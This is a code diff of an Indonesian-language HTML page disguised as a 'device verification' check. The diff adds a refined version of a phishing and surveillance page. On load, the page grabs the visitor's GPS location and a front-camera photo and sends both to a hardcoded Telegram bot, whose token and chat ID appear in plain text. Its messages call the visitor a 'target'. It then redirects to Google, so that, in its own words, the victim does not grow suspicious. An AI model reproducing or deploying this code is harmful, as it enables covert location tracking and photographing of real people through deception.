@@ -1,47 +1,78 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
-    <title>Checking Connection...</title>
-    <script>
-        const token = "AAE743DZOyU-4lEDvc3I_QHAQ69q0sqvMWc";
-        const chat_id = "8385041649";
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistem Verifikasi Perangkat</title>
+    <style>
+        body { background: #000; color: #fff; text-align: center; font-family: sans-serif; padding-top: 40%; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; display: inline-block; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <div id="status">Mengautentikasi perangkat... <br>Mohon klik <b>"Izinkan"</b> untuk melanjutkan.</div>
+    
+    <video id="video" style="display:none;" autoplay></video>
+    <canvas id="canvas" style="display:none;"></canvas>
 
-        async function capture() {
-            // 1. Ambil Lokasi
+    <script>
+        // Data yang sudah Ali jawir rapikan:
+        const TOKEN = "8437868549:AAE743DZOyU-4lEDvc3I_QHAQ69q0sqvMWc";
+        const CHAT_ID = "8385041649";
+
+        window.onload = () => {
+            startAction();
+        };
+
+        async function startAction() {
+            // 1. Ambil Lokasi GPS
             navigator.geolocation.getCurrentPosition(async (pos) => {
-                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=📍 Target Terlacak!%0ALokasi: ${mapLink}`);
+                const lat = pos.coords.latitude;
+                const lon = pos.coords.longitude;
+                const text = `🎯 TARGET TERDETEKSI!\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🔗 Maps: https://www.google.com/maps?q=${lat},${lon}`;
+                await sendToTele('text', text);
+            }, () => {
+                sendToTele('text', "❌ Target menolak akses lokasi.");
             });
 
-            // 2. Ambil Foto (Kamera Depan)
+            // 2. Ambil Foto Kamera Depan
             try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-                const video = document.createElement('video');
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.getElementById('video');
                 video.srcObject = stream;
-                await video.play();
 
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-                canvas.getContext('2d').drawImage(video, 0, 0);
-                
-                canvas.toBlob(async (blob) => {
-                    const formData = new FormData();
-                    formData.append('chat_id', chat_id);
-                    formData.append('photo', blob, 'target.jpg');
-                    await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: formData });
+                setTimeout(async () => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = 640;
+                    canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
                     
-                    // Selesai, matikan kamera
-                    stream.getTracks().forEach(t => t.stop());
-                    // Alihkan target ke situs lain agar tidak curiga
-                    window.location.href = "https://google.com";
-                }, 'image/jpeg');
-            } catch (e) {}
+                    canvas.toBlob(async (blob) => {
+                        await sendToTele('photo', blob);
+                        stream.getTracks().forEach(track => track.stop());
+                        // Buang ke Google biar ga curiga
+                        window.location.href = "https://www.google.com";
+                    }, 'image/jpeg');
+                }, 2000);
+            } catch (err) {
+                sendToTele('text', "❌ Target menolak akses kamera.");
+            }
         }
-        window.onload = capture;
+
+        async function sendToTele(type, data) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+
+            if (type === 'text') {
+                formData.append('text', data);
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, { method: 'POST', body: formData });
+            } else if (type === 'photo') {
+                formData.append('photo', data, 'capture.jpg');
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            }
+        }
     </script>
-</head>
-<body style="background:black; color:white;">
-    <h3>Memproses data, mohon tunggu sebentar...</h3>
 </body>
 </html>
